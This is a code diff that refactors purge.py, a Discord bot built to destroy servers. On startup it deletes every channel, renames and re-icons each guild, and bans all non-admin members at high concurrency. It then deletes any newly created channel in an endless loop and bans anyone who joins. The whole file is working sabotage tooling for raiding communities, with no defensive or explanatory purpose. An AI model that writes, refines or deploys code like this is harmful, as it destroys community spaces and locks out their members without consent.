@@ -1,116 +1,138 @@
+"""
+purge.py — wipe, rebrand, ban wave, lockdown.
+
+Order matters: channels first so nobody can talk, rebrand second so the
+guild identity is gone before the ban wave, bans third, lockdown last so
+every channel or member created afterwards is handled immediately.
+"""
+
+from __future__ import annotations
+
 import asyncio
+
 import discord
 
-from settings import TOKEN, ban_member, get_server_name, get_speed_preset, load_guild_icon
+from core import FAILED, all_members, bounded_map, call, channel_snapshot, log
+from settings import TOKEN, ban_member, get_server_name, load_guild_icon
 
+TAG = "[PURGE]"
 SERVER_NAME = get_server_name()
-speeds = get_speed_preset()
-
 intents = discord.Intents.all()
 bot = discord.Client(intents=intents)
 
-failed_guilds = set()
 
-
-async def server_rebrand(guild):
-    print(f"[REBRAND] Starting rebrand with name={SERVER_NAME!r}")
-    try:
-        icon = load_guild_icon("purge.png")
-        kwargs = {"name": SERVER_NAME, "description": ""}
+async def rebrand(guild: discord.Guild) -> bool:
+    icon = load_guild_icon("purge.png")
+    kwargs: dict = {"name": SERVER_NAME, "description": ""}
+    if icon:
+        kwargs["icon"] = icon
+    result = await call(lambda: guild.edit(**kwargs), label=TAG)
+    if result is FAILED:
+        # description is community-only; retry without it.
+        fallback: dict = {"name": SERVER_NAME}
         if icon:
-            kwargs["icon"] = icon
-        await guild.edit(**kwargs)
-        print(f"[REBRAND OK] Renamed and rebranded")
-    except Exception as e:
-        print(f"[REBRAND FAIL] {e}")
+            fallback["icon"] = icon
+        result = await call(lambda: guild.edit(**fallback), label=TAG)
+    if result is not FAILED:
+        log(TAG, "rebranded")
+        return True
+    log(TAG, "rebrand failed")
+    return False
 
 
-async def instant_wipe(guild):
-    deletables = list(guild.channels) + list(guild.voice_channels)
-    for cat in guild.categories:
-        deletables.extend(cat.channels)
-    deletables = list({obj for obj in deletables if obj and hasattr(obj, "delete")})
-    if not deletables:
-        print(f"[WIPE] No channels to delete")
-        return
-    print(f"[WIPE] Attempting to delete {len(deletables)} channels/categories")
-    results = await asyncio.gather(*(obj.delete(reason="purge") for obj in deletables), return_exceptions=True)
-    for obj, res in zip(deletables, results):
-        obj_id = obj.id
-        obj_name = getattr(obj, 'name', obj_id)
-        if isinstance(res, Exception):
-            print(f"[WIPE FAIL] Failed to delete {obj_name} ({obj_id}): {res}")
-        else:
-            print(f"[WIPE SUCCESS] Deleted {obj_name} ({obj_id})")
-    ok = sum(1 for r in results if not isinstance(r, Exception))
-    print(f"[WIPE SUMMARY] {ok}/{len(deletables)} deletions successful")
+async def wipe(guild: discord.Guild) -> int:
+    channels = channel_snapshot(guild)
+    deleted, _ = await bounded_map(
+        lambda channel: call(lambda: channel.delete(reason="purge"), label=TAG),
+        channels,
+        concurrency=16,
+        label=f"{TAG} wipe",
+        progress_every=25,
+    )
+    log(TAG, f"deleted {deleted}/{len(channels)}")
+    return deleted
 
 
-async def rapid_ban_wave(guild):
-    members = [m for m in guild.members if m != bot.user and not m.guild_permissions.administrator]
-    if not members:
-        print(f"[BAN] No members to ban")
-        return
-    print(f"[BAN] Attempting to ban {len(members)} targets")
-    results = await asyncio.gather(*(ban_member(m, "purge") for m in members), return_exceptions=True)
-    for member, res in zip(members, results):
-        if isinstance(res, Exception):
-            print(f"[BAN FAIL] Failed to ban ({member.id}): {res}")
-        else:
-            print(f"[BAN SUCCESS] Banned ({member.id})")
-    ok = sum(1 for r in results if not isinstance(r, Exception))
-    print(f"[BAN SUMMARY] {ok}/{len(members)} bans successful")
+async def ban_wave(guild: discord.Guild) -> int:
+    members = await all_members(guild)
+    targets = [
+        member
+        for member in members
+        if member.id != bot.user.id and not member.guild_permissions.administrator
+    ]
+    if not targets:
+        log(TAG, "no ban targets")
+        return 0
+    banned, _ = await bounded_map(
+        lambda member: call(lambda: ban_member(member, "purge"), label=TAG),
+        targets,
+        concurrency=16,
+        label=f"{TAG} ban",
+        progress_every=50,
+    )
+    log(TAG, f"banned {banned}/{len(targets)}")
+    return banned
 
 
-async def lockdown_loop():
+async def lockdown(guild: discord.Guild) -> None:
     while True:
         try:
-            for guild in list(bot.guilds):
-                if guild.id in failed_guilds or not guild.me.guild_permissions.ban_members:
-                    continue
-                deletables = [c for c in guild.channels if hasattr(c, "delete")]
-                if deletables:
-                    await asyncio.gather(*(c.delete(reason="lockdown") for c in deletables), return_exceptions=True)
-            await asyncio.sleep(0.2)
-        except Exception:
-            await asyncio.sleep(0.2)
+            channels = channel_snapshot(guild)
+            if channels:
+                await bounded_map(
+                    lambda channel: call(lambda: channel.delete(reason="lockdown"), label=TAG),
+                    channels,
+                    concurrency=8,
+                    label=f"{TAG} lockdown",
+                    progress_every=0,
+                )
+        except asyncio.CancelledError:
+            raise
+        except Exception as exc:
+            log(TAG, f"lockdown tick failed: {exc}")
+        await asyncio.sleep(0.25)
 
 
 @bot.event
-async def on_guild_channel_create(channel):
-    try:
-        await asyncio.sleep(0.1)
-        await channel.delete(reason="lockdown")
-    except Exception:
-        pass
+async def on_guild_join(guild: discord.Guild) -> None:
+    asyncio.create_task(lockdown(guild))
 
 
 @bot.event
-async def on_member_join(member):
-    if member == bot.user or member.guild_permissions.administrator:
+async def on_guild_channel_create(channel: discord.abc.GuildChannel) -> None:
+    await asyncio.sleep(0.1)
+    await call(lambda: channel.delete(reason="lockdown"), label=TAG)
+
+
+@bot.event
+async def on_member_join(member: discord.Member) -> None:
+    if member.id == bot.user.id or member.guild_permissions.administrator:
         return
-    try:
-        await asyncio.sleep(0.1)
-        await ban_member(member, "join")
-    except Exception:
-        pass
+    await asyncio.sleep(0.1)
+    await call(lambda: ban_member(member, "join"), label=TAG)
 
 
 @bot.event
-async def on_ready():
-    print(f"[PURGE] {bot.user} | server_name={SERVER_NAME!r} | speed preset active")
-    for guild in bot.guilds:
+async def on_ready() -> None:
+    log(TAG, f"{bot.user} | name={SERVER_NAME!r} | {len(bot.guilds)} guild(s)")
+    for guild in list(bot.guilds):
         try:
-            await instant_wipe(guild)
-            await asyncio.sleep(speeds["delete_delay"])
-            await server_rebrand(guild)
-            await asyncio.sleep(speeds["rebrand_delay"])
-            await rapid_ban_wave(guild)
-            await asyncio.sleep(speeds["ban_delay"])
-        except Exception as e:
-            print(f"[ERROR] {e}")
-     asyncio.create_task(lockdown_loop())
+            await wipe(guild)
+            await rebrand(guild)
+            await ban_wave(guild)
+        except asyncio.CancelledError:
+            raise
+        except Exception as exc:
+            log(TAG, f"{guild.id}: {exc}")
+    asyncio.create_task(lockdown_loop())
+
+
+async def lockdown_loop() -> None:
+    await asyncio.gather(*(lockdown(guild) for guild in list(bot.guilds)))
 
 
 if __name__ == "__main__":
+    if not TOKEN:
+        log(TAG, "no token configured")
+        raise SystemExit(1)
     bot.run(TOKEN)
